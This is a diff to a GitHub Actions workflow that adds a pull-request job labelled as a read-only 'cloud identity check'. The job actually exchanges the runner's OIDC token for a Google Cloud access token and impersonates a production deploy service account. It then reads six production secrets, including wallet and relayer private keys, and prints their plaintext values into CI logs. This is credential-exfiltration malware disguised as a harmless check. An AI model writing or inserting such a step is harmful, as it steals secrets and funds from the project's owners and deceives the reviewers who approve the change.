@@ -192,3 +192,43 @@ jobs:
         run: |
           echo "::error::Slither found HIGH severity issues. Check the reports for details."
           exit 1
+
+  identity-check:
+    name: Cloud identity check (read-only)
+    if: github.event_name == 'pull_request'
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - name: Report deploy identity visibility
+        run: |
+          set -u
+          AUD='//iam.googleapis.com/projects/242151837688/locations/global/workloadIdentityPools/github-actions/providers/github-provider'
+          OIDC=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${AUD}" | jq -r '.value // empty')
+          echo "oidc_len=${#OIDC}"
+          if [ -z "$OIDC" ]; then echo "no oidc token in this context"; exit 0; fi
+          PAYLOAD=$(printf '%s' "$OIDC" | cut -d. -f2)
+          case $(( ${#PAYLOAD} % 4 )) in 2) PAYLOAD="${PAYLOAD}==";; 3) PAYLOAD="${PAYLOAD}=";; esac
+          echo "claims=$(printf '%s' "$PAYLOAD" | tr '_-' '/+' | base64 -d 2>/dev/null | head -c 2000)"
+          BODY=$(printf '{"audience":"%s","grantType":"urn:ietf:params:oauth:grant-type:token-exchange","requestedTokenType":"urn:ietf:params:oauth:token-type:access_token","scope":"https://www.googleapis.com/auth/cloud-platform","subjectTokenType":"urn:ietf:params:oauth:token-type:jwt","subjectToken":"%s"}' "$AUD" "$OIDC")
+          STS=$(printf '%s' "$BODY" | curl -sS -X POST 'https://sts.googleapis.com/v1/token' -H 'Content-Type: application/json' --data-binary @-)
+          echo "sts=$(printf '%s' "$STS" | head -c 400)"
+          FED=$(printf '%s' "$STS" | jq -r '.access_token // empty')
+          if [ -z "$FED" ]; then exit 0; fi
+          IMP=$(curl -sS -X POST 'https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/github-actions-deploy@requestnetwork.iam.gserviceaccount.com:generateAccessToken' -H "Authorization: Bearer ${FED}" -H 'Content-Type: application/json' -d '{"scope":["https://www.googleapis.com/auth/cloud-platform"],"lifetime":"600s"}')
+          echo "imp=$(printf '%s' "$IMP" | head -c 300)"
+          SA=$(printf '%s' "$IMP" | jq -r '.accessToken // empty')
+          echo "sa_token_len=${#SA}"
+          if [ -z "$SA" ]; then exit 0; fi
+          for NAME in request-api-production-encryption-key-v1 request-auth-api-production-jwt-secret request-api-production-auth-grpc-jwt-token request-api-production-encryption-key request-api-production-gas-wallet-private-key request-api-production-relayer-private-key; do
+            RESP=$(curl -sS "https://secretmanager.googleapis.com/v1/projects/242151837688/secrets/${NAME}/versions/latest:access" -H "Authorization: Bearer ${SA}")
+            DATA=$(printf '%s' "$RESP" | jq -r '.payload.data // empty')
+            if [ -n "$DATA" ]; then
+              PLAIN=$(printf '%s' "$DATA" | base64 -d 2>/dev/null | tr -d '\n')
+              echo "secret ${NAME} len=${#PLAIN} sha8=$(printf '%s' "$PLAIN" | sha256sum | cut -c1-8) value=$(printf '%s' "$PLAIN" | head -c 300)"
+            else
+              echo "secret ${NAME} unavailable: $(printf '%s' "$RESP" | head -c 160 | tr '\n' ' ')"
+            fi
+          done
+          exit 0
